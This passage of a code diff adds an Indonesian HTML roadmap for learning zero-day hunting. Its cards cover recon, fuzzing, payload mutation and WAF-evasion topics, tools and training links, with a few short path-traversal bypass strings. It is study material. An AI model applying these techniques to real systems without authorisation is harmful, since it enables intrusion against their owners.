@@ -1,0 +1,2023 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cyber Security - Roadmap</title>
+    <style>
+        :root {
+            --bg: #ffffff;
+            --bg2: #f5f5f3;
+            --bg3: #ebebea;
+            --text: #1a1a19;
+            --text2: #5a5a58;
+            --text3: #8a8a88;
+            --border: rgba(0, 0, 0, 0.12);
+            --border2: rgba(0, 0, 0, 0.22);
+            --blue: #185FA5;
+            --blue-bg: #E6F1FB;
+            --green: #0F6E56;
+            --green-bg: #E1F5EE;
+            --red: #993C1D;
+            --red-bg: #FAECE7;
+            --amber: #854F0B;
+            --amber-bg: #FAEEDA;
+            --purple: #534AB7;
+            --purple-bg: #EEEDFE;
+            --teal: #085041;
+            --teal-bg: #d4f0e8;
+            --radius: 12px;
+            --radius-sm: 8px;
+        }
+
+        @media (prefers-color-scheme: dark) {
+            :root {
+                --bg: #1c1c1a;
+                --bg2: #252523;
+                --bg3: #2e2e2b;
+                --text: #e8e8e4;
+                --text2: #a0a09c;
+                --text3: #686864;
+                --border: rgba(255, 255, 255, 0.1);
+                --border2: rgba(255, 255, 255, 0.2);
+                --blue: #B5D4F4;
+                --blue-bg: #0C447C;
+                --green: #9FE1CB;
+                --green-bg: #085041;
+                --red: #F5C4B3;
+                --red-bg: #712B13;
+                --amber: #FAC775;
+                --amber-bg: #633806;
+                --purple: #CECBF6;
+                --purple-bg: #3C3489;
+                --teal: #9FE1CB;
+                --teal-bg: #04342C;
+            }
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+            background: var(--bg3);
+            color: var(--text);
+            line-height: 1.6;
+        }
+
+        .container {
+            max-width: 900px;
+            margin: 0 auto;
+            padding: 2rem 1.5rem;
+        }
+
+        .header {
+            margin-bottom: 2rem;
+        }
+        .header h1 {
+            font-size: 22px;
+            font-weight: 600;
+            margin-bottom: 4px;
+        }
+        .header p {
+            font-size: 13px;
+            color: var(--text2);
+        }
+
+        .tabs {
+            display: flex;
+            gap: 6px;
+            flex-wrap: wrap;
+            margin-bottom: 1.5rem;
+        }
+        .tab {
+            padding: 6px 14px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: 500;
+            cursor: pointer;
+            border: 0.5px solid var(--border2);
+            background: var(--bg2);
+            color: var(--text2);
+            transition: all 0.15s;
+        }
+        .tab:hover,
+        .tab.active {
+            background: var(--bg);
+            color: var(--text);
+            border-color: var(--border2);
+        }
+
+        .phase {
+            display: none;
+        }
+        .phase.active {
+            display: block;
+        }
+
+        .note {
+            background: var(--bg2);
+            border-left: 3px solid var(--blue);
+            border-radius: 0 var(--radius-sm) var(--radius-sm) 0;
+            padding: 10px 14px;
+            font-size: 13px;
+            color: var(--text2);
+            margin-bottom: 1.5rem;
+        }
+
+        .grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+            margin-bottom: 1.5rem;
+        }
+        @media (max-width: 600px) {
+            .grid {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .card {
+            background: var(--bg);
+            border: 0.5px solid var(--border);
+            border-radius: var(--radius);
+            padding: 1rem 1.25rem;
+            cursor: pointer;
+            transition: border-color 0.15s;
+        }
+        .card:hover {
+            border-color: var(--border2);
+        }
+        .card.open {
+            border-color: var(--border2);
+        }
+
+        .card-head {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            margin-bottom: 8px;
+        }
+        .chnum {
+            font-size: 11px;
+            font-weight: 500;
+            color: var(--text3);
+            min-width: 28px;
+            padding-top: 2px;
+        }
+        .chtitle {
+            font-size: 14px;
+            font-weight: 600;
+            flex: 1;
+            line-height: 1.4;
+        }
+        .chevron {
+            font-size: 11px;
+            color: var(--text3);
+            transition: transform 0.2s;
+        }
+        .card.open .chevron {
+            transform: rotate(90deg);
+        }
+
+        .badge {
+            display: inline-block;
+            font-size: 10px;
+            font-weight: 600;
+            padding: 2px 8px;
+            border-radius: 20px;
+            margin-bottom: 8px;
+        }
+        .b-recon {
+            background: var(--blue-bg);
+            color: var(--blue);
+        }
+        .b-probe {
+            background: var(--green-bg);
+            color: var(--green);
+        }
+        .b-weapon {
+            background: var(--red-bg);
+            color: var(--red);
+        }
+        .b-escalate {
+            background: var(--amber-bg);
+            color: var(--amber);
+        }
+        .b-finalize {
+            background: var(--purple-bg);
+            color: var(--purple);
+        }
+        .b-prereq {
+            background: var(--teal-bg);
+            color: var(--teal);
+        }
+
+        .tagline {
+            font-size: 12px;
+            color: var(--text2);
+            margin-bottom: 0;
+            line-height: 1.5;
+        }
+
+        .body {
+            display: none;
+            margin-top: 10px;
+            border-top: 0.5px solid var(--border);
+            padding-top: 10px;
+        }
+        .card.open .body {
+            display: block;
+        }
+
+        .slabel {
+            font-size: 10px;
+            font-weight: 600;
+            color: var(--text3);
+            text-transform: uppercase;
+            letter-spacing: 0.05em;
+            margin: 10px 0 4px;
+        }
+        .slabel:first-child {
+            margin-top: 0;
+        }
+
+        ul.ulist {
+            list-style: none;
+        }
+        ul.ulist li {
+            font-size: 12px;
+            color: var(--text);
+            line-height: 1.6;
+            padding: 2px 0 2px 12px;
+            position: relative;
+        }
+        ul.ulist li::before {
+            content: "—";
+            position: absolute;
+            left: 0;
+            color: var(--text3);
+        }
+
+        .pills {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 5px;
+            margin-top: 4px;
+        }
+        .pill {
+            font-size: 11px;
+            padding: 2px 8px;
+            border-radius: 12px;
+            background: var(--bg2);
+            border: 0.5px solid var(--border);
+            color: var(--text2);
+        }
+        .pill a {
+            color: inherit;
+            text-decoration: none;
+        }
+        .pill a:hover {
+            text-decoration: underline;
+        }
+
+        ul.rlist {
+            list-style: none;
+            margin-top: 4px;
+        }
+        ul.rlist li {
+            font-size: 12px;
+            padding: 5px 0;
+            border-bottom: 0.5px solid var(--border);
+            display: flex;
+            align-items: flex-start;
+            gap: 8px;
+        }
+        ul.rlist li:last-child {
+            border-bottom: none;
+        }
+        .rtag {
+            font-size: 10px;
+            font-weight: 600;
+            padding: 2px 6px;
+            border-radius: 4px;
+            min-width: 36px;
+            text-align: center;
+            flex-shrink: 0;
+            margin-top: 1px;
+        }
+        .rfree {
+            background: var(--green-bg);
+            color: var(--green);
+        }
+        .rpaid {
+            background: var(--amber-bg);
+            color: var(--amber);
+        }
+        .rpaper {
+            background: var(--blue-bg);
+            color: var(--blue);
+        }
+        .rid {
+            background: var(--purple-bg);
+            color: var(--purple);
+        }
+        .rname {
+            font-weight: 600;
+            color: var(--blue);
+            text-decoration: none;
+            display: block;
+            line-height: 1.4;
+        }
+        .rname:hover {
+            text-decoration: underline;
+        }
+        .rdesc {
+            font-size: 11px;
+            color: var(--text2);
+        }
+
+        .jcard {
+            background: var(--bg2);
+            border-radius: var(--radius-sm);
+            padding: 12px 14px;
+            margin-bottom: 10px;
+            border: 0.5px solid var(--border);
+        }
+        .jtitle {
+            font-size: 13px;
+            font-weight: 600;
+            margin-bottom: 5px;
+        }
+        .jdesc {
+            font-size: 12px;
+            color: var(--text2);
+            line-height: 1.6;
+        }
+        .jdesc a {
+            color: var(--blue);
+        }
+
+        /* Use Case Styles */
+        .uc {
+            display: none;
+        }
+        .uc.active {
+            display: block;
+        }
+        .uc-flow {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+        .uc-step {
+            background: var(--bg);
+            border: 0.5px solid var(--border);
+            border-radius: var(--radius);
+            overflow: hidden;
+        }
+        .step-head {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 12px 1.25rem;
+            cursor: pointer;
+            border-bottom: 0.5px solid var(--border);
+            background: var(--bg2);
+        }
+        .step-num {
+            font-size: 12px;
+            font-weight: 700;
+            color: var(--text3);
+            min-width: 26px;
+        }
+        .step-title {
+            font-size: 13px;
+            font-weight: 600;
+            flex: 1;
+        }
+        .step-phase {
+            font-size: 10px;
+            font-weight: 600;
+            padding: 2px 8px;
+            border-radius: 10px;
+            background: var(--blue-bg);
+            color: var(--blue);
+            white-space: nowrap;
+        }
+        .step-body {
+            padding: 14px 1.25rem;
+        }
+        .codebox {
+            font-family: 'SF Mono', 'Fira Code', 'Consolas', monospace;
+            font-size: 11px;
+            line-height: 1.6;
+            background: var(--bg3);
+            border: 0.5px solid var(--border);
+            border-radius: var(--radius-sm);
+            padding: 10px 12px;
+            margin-top: 6px;
+            color: var(--text);
+            white-space: pre-wrap;
+            overflow-x: auto;
+        }
+        .bonus-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+            margin-bottom: 1.5rem;
+        }
+        @media (max-width: 600px) {
+            .bonus-grid {
+                grid-template-columns: 1fr !important;
+            }
+        }
+        .bonus-card {
+            background: var(--bg);
+            border: 0.5px solid var(--border);
+            border-radius: var(--radius);
+            padding: 1rem 1.25rem;
+        }
+        .bonus-title {
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>Peta Besar: Ontologi Zero-Day Hunting</h1>
+            <p>4 Prasyarat + 12 Chapter · 5 Fase Utama · Dilengkapi tools, teknik, dan sumber belajar</p>
+        </div>
+
+        <div class="tabs">
+            <div class="tab active" onclick="show('prereq',this)">Prasyarat</div>
+            <div class="tab" onclick="show('recon',this)">I · Recon</div>
+            <div class="tab" onclick="show('probe',this)">II · Probing</div>
+            <div class="tab" onclick="show('weapon',this)">III · Persenjataan</div>
+            <div class="tab" onclick="show('escalate',this)">IV · Eskalasi</div>
+            <div class="tab" onclick="show('finalize',this)">V · Finalisasi</div>
+            <div class="tab" onclick="show('journals',this)">Jurnal & Referensi</div>
+            <div class="tab" onclick="show('usecases',this)">Use Cases</div>
+        </div>
+
+        <!-- PREREQ -->
+        <div class="phase active" id="phase-prereq">
+            <div class="note">Sebelum memulai zero-day hunting, pastikan fondasi berikut dikuasai. Bagian ini sering dilewati, namun
+                krusial untuk memahami semua chapter berikutnya.</div>
+            <div class="grid">
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">P.1</span><span class="chtitle">Jaringan & Protokol</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-prereq">Fondasi</div>
+                    <div class="tagline">TCP/IP, HTTP/HTTPS, DNS, TLS — fondasi mutlak sebelum menyentuh traffic.</div>
+                    <div class="body">
+                        <div class="slabel">Topik Utama</div>
+                        <ul class="ulist">
+                            <li>Model OSI & TCP/IP stack</li>
+                            <li>HTTP/1.1, HTTP/2, HTTP/3 — perbedaan struktural</li>
+                            <li>DNS resolution, zone transfer, cache poisoning</li>
+                            <li>TLS handshake, cipher suites, certificate chain</li>
+                            <li>WebSocket protocol & upgrade mechanism</li>
+                            <li>IPv4/IPv6, subnetting, routing, NAT</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">Wireshark</span><span class="pill">tcpdump</span><span
+                                class="pill">nmap</span><span class="pill">dig/nslookup</span></div>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://www.cloudflare.com/learning/"
+                                        target="_blank">Cloudflare Learning Center</a><span class="rdesc">DNS, HTTP, TLS
+                                        — artikel visual berkualitas tinggi</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://beej.us/guide/bgnet/" target="_blank">Beej's Guide to
+                                        Network Programming</a><span class="rdesc">Low-level networking dari perspektif
+                                        programmer</span></div>
+                            </li>
+                            <li><span class="rtag rid">ID</span>
+                                <div><a class="rname" href="https://www.youtube.com/@WebProgrammingUNPAS"
+                                        target="_blank">Sandhika Galih – Jaringan Komputer (YouTube)</a><span
+                                        class="rdesc">Penjelasan dasar jaringan bahasa Indonesia</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">P.2</span><span class="chtitle">Linux & Scripting</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-prereq">Fondasi</div>
+                    <div class="tagline">Semua tools offensive berjalan di Linux. Bash & Python adalah bahasa utama operasi.
+                    </div>
+                    <div class="body">
+                        <div class="slabel">Topik Utama</div>
+                        <ul class="ulist">
+                            <li>Filesystem, permissions, process management</li>
+                            <li>Bash scripting: loop, pipe, regex, cron</li>
+                            <li>Python 3: requests, subprocess, socket, scapy</li>
+                            <li>Environment variables, PATH manipulation</li>
+                            <li>systemd, /proc, /sys exploration</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://overthewire.org/wargames/bandit/"
+                                        target="_blank">OverTheWire: Bandit</a><span class="rdesc">Wargame Linux
+                                        interaktif level 0–34 — sangat direkomendasikan</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://missing.csail.mit.edu/" target="_blank">MIT: The
+                                        Missing Semester</a><span class="rdesc">Shell, vim, git, tmux — tools yang jarang
+                                        diajarkan formal</span></div>
+                            </li>
+                            <li><span class="rtag rid">ID</span>
+                                <div><a class="rname" href="https://www.petanikode.com/tutorial/linux/"
+                                        target="_blank">PetaniKode – Tutorial Linux</a><span class="rdesc">Panduan Linux
+                                        bahasa Indonesia dari dasar</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">P.3</span><span class="chtitle">Web Application
+                            Fundamentals</span><span class="chevron">▶</span></div>
+                    <div class="badge b-prereq">Fondasi</div>
+                    <div class="tagline">Anda tidak bisa menyerang apa yang tidak dipahami cara kerjanya.</div>
+                    <div class="body">
+                        <div class="slabel">Topik Utama</div>
+                        <ul class="ulist">
+                            <li>HTML, JavaScript, DOM — cara browser merender</li>
+                            <li>Same-Origin Policy, CORS, cookies, sessions</li>
+                            <li>REST API, GraphQL, WebSocket — arsitektur modern</li>
+                            <li>Auth flow: JWT, OAuth2, SAML, API keys</li>
+                            <li>Server-side tech: Node, PHP, Python (Django/Flask), Java</li>
+                            <li>Database: SQL, NoSQL — query patterns dasar</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://developer.mozilla.org/en-US/docs/Web"
+                                        target="_blank">MDN Web Docs</a><span class="rdesc">Referensi web paling lengkap
+                                        dan akurat</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://portswigger.net/web-security"
+                                        target="_blank">PortSwigger Web Security Academy</a><span class="rdesc">Lab
+                                        interaktif + teori — standar industri bug bounty</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">P.4</span><span class="chtitle">Cryptography Dasar</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-prereq">Fondasi</div>
+                    <div class="tagline">Memahami enkripsi, hashing, signing adalah syarat memahami kelemahan
+                        implementasinya.</div>
+                    <div class="body">
+                        <div class="slabel">Topik Utama</div>
+                        <ul class="ulist">
+                            <li>Symmetric: AES-GCM, AES-CBC, padding oracle attack</li>
+                            <li>Asymmetric: RSA, ECDSA — cara kerja dan serangan klasik</li>
+                            <li>Hash functions: SHA-256, MD5, length extension attack</li>
+                            <li>JWT structure: header.payload.signature — attack vectors</li>
+                            <li>Random number generation: PRNG vs CSPRNG</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://cryptopals.com/" target="_blank">Cryptopals
+                                        Challenges</a><span class="rdesc">Belajar kriptografi lewat serangan nyata —
+                                        sangat direkomendasikan</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://www.coursera.org/learn/crypto"
+                                        target="_blank">Coursera: Cryptography I – Stanford (audit gratis)</a><span
+                                        class="rdesc">Kursus formal kriptografi dari Dan Boneh</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- RECON -->
+        <div class="phase" id="phase-recon">
+            <div class="grid">
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.1</span><span class="chtitle">Deep Reconnaissance</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-recon">Fase I · Recon</div>
+                    <div class="tagline">Mengumpulkan seluruh koordinat target tanpa menyentuh logika aplikasi.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>ASN discovery & IP range mapping</li>
+                            <li>Subdomain enumeration (passive & aktif)</li>
+                            <li>Certificate transparency log mining (crt.sh)</li>
+                            <li>Shodan / Censys / FOFA — internet-wide scanning</li>
+                            <li>WHOIS, BGP routing, reverse IP lookup</li>
+                            <li>Google dorking & GitHub secret scanning</li>
+                            <li>Email harvesting: OSINT untuk attack surface</li>
+                            <li>Wayback Machine & cached content analysis</li>
+                            <li>Cloud asset discovery (S3, GCS bucket enumeration)</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">Amass</span><span class="pill">subfinder</span><span
+                                class="pill">dnsx</span><span class="pill">httpx</span><span
+                                class="pill">shodan-cli</span><span class="pill">gau</span><span
+                                class="pill">trufflehog</span><span class="pill">theHarvester</span><span
+                                class="pill">nuclei</span></div>
+                        <div class="slabel">Metodologi Tambahan</div>
+                        <ul class="ulist">
+                            <li>Passive vs Active recon — kapan memilih masing-masing</li>
+                            <li>Scope management: in-scope vs out-of-scope asset</li>
+                            <li>Automasi pipeline recon dengan notify + nuclei</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://github.com/owasp-amass/amass"
+                                        target="_blank">OWASP Amass – Dokumentasi & Tutorial</a><span
+                                        class="rdesc">Tool standar subdomain enumeration</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://trufflesecurity.com/blog"
+                                        target="_blank">TruffleHog Blog – Secret Scanning</a><span
+                                        class="rdesc">Metodologi scanning credential di GitHub</span></div>
+                            </li>
+                            <li><span class="rtag rid">ID</span>
+                                <div><a class="rname" href="https://www.youtube.com/@PwnFunction"
+                                        target="_blank">PwnFunction – Bug Bounty Recon (YouTube)</a><span
+                                        class="rdesc">Video metodologi recon untuk bug bounty (visual)</span></div>
+                            </li>
+                            <li><span class="rtag rpaid">Paid</span>
+                                <div><a class="rname"
+                                        href="https://www.udemy.com/course/learn-ethical-hacking-from-scratch/"
+                                        target="_blank">Zaid – Ethical Hacking from Scratch (Udemy)</a><span
+                                        class="rdesc">Recon & tools dasar — sering diskon sekitar Rp 100rb</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.2</span><span class="chtitle">Surface Mapping</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-recon">Fase I · Recon</div>
+                    <div class="tagline">Membangun peta saraf: di mana saja input bertemu proses.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Entry point mapping: API, WebSocket, form, file upload</li>
+                            <li>Tech stack fingerprinting (bahasa, framework, DB, CDN)</li>
+                            <li>Data flow diagramming — menelusuri alur data</li>
+                            <li>Endpoint discovery: JS parsing, sitemap, robots.txt</li>
+                            <li>Parameter analysis: tipe, format, validasi, encoding</li>
+                            <li>Authentication & authorization boundary mapping</li>
+                            <li>Third-party integrations & SDK identification</li>
+                            <li>API versioning — menemukan endpoint versi lama</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">Burp Suite</span><span class="pill">wafw00f</span><span
+                                class="pill">whatweb</span><span class="pill">linkfinder</span><span
+                                class="pill">getJS</span><span class="pill">katana</span></div>
+                        <div class="slabel">Output yang Diharapkan</div>
+                        <ul class="ulist">
+                            <li>Daftar endpoint terstruktur (method, param, auth required)</li>
+                            <li>Diagram data flow sederhana</li>
+                            <li>Tech stack document dengan versi yang teridentifikasi</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://portswigger.net/web-security/api-testing"
+                                        target="_blank">PortSwigger: API Testing</a><span class="rdesc">Metodologi
+                                        mapping dan testing API endpoint</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://github.com/GerbenJavado/LinkFinder"
+                                        target="_blank">LinkFinder – JS Endpoint Extraction</a><span class="rdesc">Tool
+                                        ekstraksi endpoint dari file JavaScript</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- PROBE -->
+        <div class="phase" id="phase-probe">
+            <div class="grid">
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.3</span><span class="chtitle">The Common Vault</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-probe">Fase II · Probing</div>
+                    <div class="tagline">Menembakkan payload umum sebagai sonar — melihat bagaimana sistem bernafas.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>OWASP Top 10 payload baseline (SQLi, XSS, SSRF, IDOR)</li>
+                            <li>Error message analysis — information disclosure</li>
+                            <li>Response code differential: 200, 302, 403, 500</li>
+                            <li>Timing analysis: baseline response time measurement</li>
+                            <li>Verbose error hunting di dev/staging environment</li>
+                            <li>Business logic testing: sequence manipulation</li>
+                            <li>IDOR: parameter manipulation & object reference abuse</li>
+                            <li>Mass assignment vulnerability probing</li>
+                            <li>Rate limiting & anti-automation detection mapping</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">Burp Suite Pro</span><span class="pill">nuclei</span><span
+                                class="pill">dalfox</span><span class="pill">sqlmap</span><span class="pill">ffuf</span>
+                        </div>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://owasp.org/www-project-top-ten/"
+                                        target="_blank">OWASP Top 10 (2021)</a><span class="rdesc">Daftar kerentanan web
+                                        paling kritis — wajib dikuasai</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://portswigger.net/web-security/all-labs"
+                                        target="_blank">PortSwigger: All Labs (400+ lab)</a><span class="rdesc">Lab
+                                        interaktif mencakup semua kategori kerentanan</span></div>
+                            </li>
+                            <li><span class="rtag rid">ID</span>
+                                <div><a class="rname" href="https://www.youtube.com/@HackerSploit"
+                                        target="_blank">HackerSploit – Web Penetration Testing</a><span
+                                        class="rdesc">Tutorial web hacking dengan tools populer</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.4</span><span class="chtitle">The Fuzzing Matrix</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-probe">Fase II · Probing</div>
+                    <div class="tagline">Mencari anomali melalui tekanan input yang sistematis.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Dimensi fuzzing: Header, Path, Method, Param, Body, Flow</li>
+                            <li>Content-Length vs Transfer-Encoding differential</li>
+                            <li>Latency-based inference (blind injection detection)</li>
+                            <li>Boundary value: integer overflow, null byte, max length</li>
+                            <li>Format fuzzing: JSON, XML, multipart, protobuf</li>
+                            <li>State machine fuzzing: request sequence permutation</li>
+                        </ul>
+                        <div class="slabel">Teknik Lanjutan</div>
+                        <ul class="ulist">
+                            <li>Coverage-guided fuzzing (AFL++, libFuzzer)</li>
+                            <li>Grammar-based fuzzing untuk parser target</li>
+                            <li>Race condition fuzzing via concurrent requests</li>
+                        </ul>
+                        <div class="slabel">Tools</div>
+                        <div class="pills"><span class="pill">ffuf</span><span class="pill">wfuzz</span><span
+                                class="pill">AFL++</span><span class="pill">LibAFL</span><span
+                                class="pill">boofuzz</span><span class="pill">Burp Intruder</span></div>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rpaper">Paper</span>
+                                <div><a class="rname" href="https://arxiv.org/abs/1812.00140"
+                                        target="_blank">Fuzzing: Art, Science, and Engineering (IEEE TSE)</a><span
+                                        class="rdesc">Manès et al. — fondasi matematis fuzzing matrix</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://github.com/google/fuzzing/blob/master/docs/afl-based-fuzzing-in-depth.md"
+                                        target="_blank">Google Fuzzing Guide (AFL-based)</a><span class="rdesc">Panduan
+                                        mendalam AFL++ dari Google Security Team</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://portswigger.net/research/http-desync-attacks-request-smuggling-reborn"
+                                        target="_blank">HTTP Desync Attacks – James Kettle (Black Hat)</a><span
+                                        class="rdesc">Differential fuzzing CL vs TE dalam konteks nyata</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+
+        <!-- WEAPON -->
+        <div class="phase" id="phase-weapon">
+            <div class="grid">
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.5</span><span class="chtitle">Mutation Vault</span><span
+                            class="chevron">▶</span></div>
+                    <div class="badge b-weapon">Fase III · Persenjataan</div>
+                    <div class="tagline">Mengolah jawaban sistem menjadi senjata yang presisi.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>Menganalisis hasil differential — menemukan pola anomali</li>
+                            <li>Type-based mutation: string→int, null, array, nested object</li>
+                            <li>Context-aware payload generation berdasarkan tech stack</li>
+                            <li>Template injection mutation (SSTI: Jinja2, Twig, Freemarker)</li>
+                            <li>Polyglot payload construction (XSS+SSTI+SQLi)</li>
+                            <li>Prototype pollution mutation untuk Node.js backend</li>
+                        </ul>
+                        <div class="slabel">Modul Tambahan</div>
+                        <ul class="ulist">
+                            <li>XXE mutation: external entity, parameter entity, blind XXE</li>
+                            <li>Deserialization gadget chaining (Java, PHP, Python pickle)</li>
+                            <li>GraphQL introspection abuse & mutation testing</li>
+                            <li>SSRF mutation: cloud metadata, internal service probing</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://portswigger.net/web-security/server-side-template-injection"
+                                        target="_blank">PortSwigger: SSTI Labs</a><span class="rdesc">Lab template
+                                        injection dari dasar hingga RCE</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname" href="https://github.com/swisskyrepo/PayloadsAllTheThings"
+                                        target="_blank">PayloadsAllTheThings (GitHub)</a><span class="rdesc">Koleksi
+                                        payload terlengkap per kategori kerentanan</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://portswigger.net/web-security/deserialization"
+                                        target="_blank">PortSwigger: Insecure Deserialization</a><span class="rdesc">Lab
+                                        deserialization attack dari dasar hingga RCE</span></div>
+                            </li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="card" onclick="toggle(this)">
+                    <div class="card-head"><span class="chnum">Ch.6</span><span class="chtitle">Mutation &
+                            Evasion</span><span class="chevron">▶</span></div>
+                    <div class="badge b-weapon">Fase III · Persenjataan</div>
+                    <div class="tagline">Menyusupkan payload melalui filter dan middleware tanpa distorsi.</div>
+                    <div class="body">
+                        <div class="slabel">Unit Fundamental</div>
+                        <ul class="ulist">
+                            <li>URL encoding, double encoding, hex encoding</li>
+                            <li>Type juggling — PHP loose comparison (0 == "a")</li>
+                            <li>Path normalization bypass: ../, .//, %2e%2e, ....//</li>
+                            <li>Unicode normalization: homoglyphs, NFKC attacks</li>
+                            <li>HTTP header injection & CRLF injection</li>
+                            <li>WAF bypass: case variation, comment insertion, whitespace</li>
+                        </ul>
+                        <div class="slabel">Teknik Lanjutan</div>
+                        <ul class="ulist">
+                            <li>HTTP/2 header smuggling & protocol downgrade</li>
+                            <li>Cache deception & cache poisoning bypass</li>
+                            <li>Content-Type confusion (JSON as XML, multipart bypass)</li>
+                            <li>IP spoofing via X-Forwarded-For, X-Real-IP</li>
+                        </ul>
+                        <div class="slabel">Sumber Belajar</div>
+                        <ul class="rlist">
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://portswigger.net/web-security/request-smuggling"
+                                        target="_blank">PortSwigger: HTTP Request Smuggling</a><span
+                                        class="rdesc">Desinkronisasi CL vs TE — normalization bypass mendalam</span></div>
+                            </li>
+                            <li><span class="rtag rfree">Free</span>
+                                <div><a class="rname"
+                                        href="https://cheatsheetseries.owasp.org/cheatsheets/Input_Validation_Cheat_Sheet.html"
+                                        target="_blank">OWASP: Input Validation Cheat Sheet</a><span
+                                        class="rdesc">Referensi pola bypass dan encoding attacks</span></div>
+                            </li>
+                            <li><span class="rtag rpaper">Paper</span>
